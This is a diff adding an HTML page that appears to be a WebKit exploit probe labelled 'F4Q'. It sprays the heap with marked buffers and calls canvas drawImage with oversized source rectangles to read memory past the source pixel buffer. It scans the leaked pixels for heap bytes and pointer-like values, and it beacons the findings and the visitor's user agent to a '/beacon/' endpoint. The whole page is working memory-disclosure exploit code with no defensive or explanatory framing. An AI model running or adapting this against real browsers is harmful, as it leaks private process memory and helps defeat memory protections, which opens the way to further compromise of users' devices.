@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>F4Q drawImage source overread — canvas blit past source buffer</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F4Q: drawImage source overread → heap bytes as pixels (14.20 Pro)</pre>
+<script>
+'use strict';
+/*
+  F4Q: WebKit zero-fills short PNG rows (f4o/f4p). The leak must come from
+  the canvas BLIT, not the decoder. drawImage(src, sx, sy, sw, sh, dx, dy,
+  dw, dh) with source rect LARGER than src -> WebKit reads past src's pixel
+  buffer into adjacent heap, draws it to dst canvas. getImageData reveals.
+
+  Vectors:
+    1) srcCanvas 64x64 (heap pixel buffer) -> dst 256x256, source rect
+       256x256. Reads past 64x64 buffer (16384 B) into heap.
+    2) srcImage (64x64 PNG) -> same.
+    3) srcCanvas 64x64 -> dst 512x512, source 512x512 (more overread).
+    4) createImageBitmap(srcCanvas) -> drawImage source overread.
+  Heap spray 200xAB(4096) 0xDEAD first.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+var _imgs = []; for (var i = 0; i < 40; i++) _imgs.push(new Image());
+var _ix = 0;
+function bk(tag, d) {
+  var img = _imgs[_ix++] || (new Image());
+  img.src = '/beacon/F4Q-' + tag + '?d=' + encodeURIComponent(String(d).slice(0, 800)) + '&t=' + Date.now();
+}
+bk('BOOT', navigator.userAgent.slice(0, 80));
+
+bk('SPRAY', '200 x AB(4096) 0xDEAD');
+var sprays = [];
+for (var i = 0; i < 200; i++) { var ab = new ArrayBuffer(4096); var v = new Uint32Array(ab); for (var j = 0; j < v.length; j++) v[j] = 0xDEAD0000 | (i << 8) | (j & 0xFF); sprays.push(ab); }
+
+function mkSrcCanvas(w, h, fill) {
+  var c = document.createElement('canvas'); c.width = w; c.height = h;
+  var x = c.getContext('2d');
+  x.fillStyle = fill; x.fillRect(0, 0, w, h);
+  /* checker so we can see where src ends and overread begins */
+  x.fillStyle = '#000000';
+  for (var yy = 0; yy < h; yy += 8) for (var xx = 0; xx < w; xx += 8) if (((xx >> 3) + (yy >> 3)) & 1) x.fillRect(xx, yy, 8, 8);
+  return c;
+}
+function rowHex(data, W, r, n) {
+  var s = [];
+  for (var x = 0; x < n; x++) { var i = (r * W + x) * 4; s.push(data[i].toString(16).padStart(2,'0') + data[i+1].toString(16).padStart(2,'0') + data[i+2].toString(16).padStart(2,'0') + data[i+3].toString(16).padStart(2,'0')); }
+  return s.join(' ');
+}
+function scanOverread(data, W, H, srcW, srcH, label) {
+  /* region past src (rows srcH..H, cols srcW..W) = overread heap */
+  var nz = 0, first = [], ptrs = [];
+  var _b8 = new ArrayBuffer(8), _u8 = new Uint8Array(_b8), _u32 = new Uint32Array(_b8);
+  for (var r = srcH; r < H; r++) {
+    for (var x = 0; x < W; x++) {
+      var i = (r * W + x) * 4;
+      if (data[i] || data[i+1] || data[i+2] || data[i+3]) {
+        nz++;
+        if (first.length < 10) first.push('r' + r + 'x' + x + '=' + data[i].toString(16).padStart(2,'0') + data[i+1].toString(16).padStart(2,'0') + data[i+2].toString(16).padStart(2,'0') + data[i+3].toString(16).padStart(2,'0'));
+      }
+      if (x % 8 === 0 && x + 8 <= W * 4) {
+        _u8[0]=data[i];_u8[1]=data[i+1];_u8[2]=data[i+2];_u8[3]=data[i+3];
+        _u8[4]=data[i+4];_u8[5]=data[i+5];_u8[6]=data[i+6];_u8[7]=data[i+7];
+        var lo=_u32[0], hi=_u32[1];
+        if ((hi >= 1 && hi <= 0x7FFF) || (hi >= 0x2800 && hi <= 0xFFFF)) { if (lo !== 0 && ptrs.length < 12) ptrs.push('r'+r+'@'+x+'=0x'+hi.toString(16).padStart(8,'0')+lo.toString(16).padStart(8,'0')); }
+      }
+    }
+  }
+  bk(label + '-NZ', 'overread nonzero=' + nz + ' first: ' + first.join(' '));
+  if (ptrs.length) bk(label + '-PTRS', ptrs.join(' '));
+}
+
+/* V1: srcCanvas 64x64 -> dst 256x256, source rect 256x256 */
+(function() {
+  var src = mkSrcCanvas(64, 64, '#3366ff');
+  var dst = document.createElement('canvas'); dst.width = 256; dst.height = 256;
+  var dctx = dst.getContext('2d');
+  dctx.drawImage(src, 0, 0, 256, 256, 0, 0, 256, 256);
+  var data = dctx.getImageData(0, 0, 256, 256).data;
+  bk('V1-R0', rowHex(data, 256, 0, 8));
+  bk('V1-R63', rowHex(data, 256, 63, 8));
+  bk('V1-R64', rowHex(data, 256, 64, 8));
+  bk('V1-R128', rowHex(data, 256, 128, 8));
+  scanOverread(data, 256, 256, 64, 64, 'V1');
+})();
+
+/* V2: srcImage 64x64 PNG -> dst 256x256 source 256x256 */
+(function() {
+  /* build tiny 64x64 PNG (solid) */
+  var crcT = (function(){var t=[];for(var n=0;n<256;n++){var c=n;for(var k=0;k<8;k++)c=(c&1)?(0xEDB88320^(c>>>1)):(c>>>1);t[n]=c>>>0;}return t;})();
+  function crc32(b){var c=0xFFFFFFFF;for(var i=0;i<b.length;i++)c=crcT[(c^b[i])&0xFF]^(c>>>8);return (c^0xFFFFFFFF)>>>0;}
+  function u32be(v){return [(v>>24)&0xFF,(v>>16)&0xFF,(v>>8)&0xFF,v&0xFF];}
+  function chunk(type,data){var t=[];for(var i=0;i<4;i++)t.push(type.charCodeAt(i));return u32be(data.length).concat(t,data,u32be(crc32(t.concat(data))));}
+  function adler(b){var a=1,bb=0;for(var i=0;i<b.length;i++){a=(a+b[i])%65521;bb=(bb+a)%65521;}return ((bb<<16)|a)>>>0;}
+  function zlibS(raw){var o=[0x78,0x01];o.push(0x01);o=o.concat([raw.length&0xFF,(raw.length>>8)&0xFF,(~raw.length)&0xFF,((~raw.length)>>8)&0xFF]);for(var i=0;i<raw.length;i++)o.push(raw[i]);return o.concat(u32be(adler(raw)));}
+  var W=64,H=64,raw=[];
+  for(var r=0;r<H;r++){raw.push(0x00);for(var x=0;x<W;x++)raw.push(0x33,0x66,0xff,0xff);}
+  var ihdr=u32be(W).concat(u32be(H),[8,6,0,0,0]);
+  var png=[0x89,0x50,0x4E,0x47,0x0D,0x0A,0x1A,0x0A].concat(chunk('IHDR',ihdr),chunk('IDAT',zlibS(raw)),chunk('IEND',[]));
+  var bin='';for(var i=0;i<png.length;i++)bin+=String.fromCharCode(png[i]);
+  var img=new Image();
+  img.onload=function(){
+    var dst=document.createElement('canvas');dst.width=256;dst.height=256;
+    var dctx=dst.getContext('2d');
+    dctx.drawImage(img,0,0,256,256,0,0,256,256);
+    var data=dctx.getImageData(0,0,256,256).data;
+    bk('V2-R64',rowHex(data,256,64,8));
+    bk('V2-R128',rowHex(data,256,128,8));
+    scanOverread(data,256,256,64,64,'V2');
+  };
+  img.onerror=function(){bk('V2-ERR','decode failed');};
+  img.src='data:image/png;base64,'+btoa(bin);
+})();
+
+/* V3: srcCanvas 64x64 -> dst 512x512, source 512x512 (bigger overread) */
+(function() {
+  var src = mkSrcCanvas(64, 64, '#ff6633');
+  var dst = document.createElement('canvas'); dst.width = 512; dst.height = 512;
+  var dctx = dst.getContext('2d');
+  dctx.drawImage(src, 0, 0, 512, 512, 0, 0, 512, 512);
+  var data = dctx.getImageData(0, 0, 512, 512).data;
+  bk('V3-R64', rowHex(data, 512, 64, 8));
+  bk('V3-R256', rowHex(data, 512, 256, 8));
+  scanOverread(data, 512, 512, 64, 64, 'V3');
+})();
+
+/* V4: createImageBitmap(srcCanvas) -> drawImage source overread */
+(function() {
+  var src = mkSrcCanvas(64, 64, '#33ff66');
+  if (typeof createImageBitmap === 'function') {
+    createImageBitmap(src).then(function(bmp) {
+      var dst = document.createElement('canvas'); dst.width = 256; dst.height = 256;
+      var dctx = dst.getContext('2d');
+      dctx.drawImage(bmp, 0, 0, 256, 256, 0, 0, 256, 256);
+      var data = dctx.getImageData(0, 0, 256, 256).data;
+      bk('V4-R64', rowHex(data, 256, 64, 8));
+      scanOverread(data, 256, 256, 64, 64, 'V4');
+    }).catch(function(e) { bk('V4-ERR', e.message); });
+  } else { bk('V4-ERR', 'no createImageBitmap'); }
+})();
+bk('DONE-START', '4 vectors');
+</script>
+</body>
+</html>
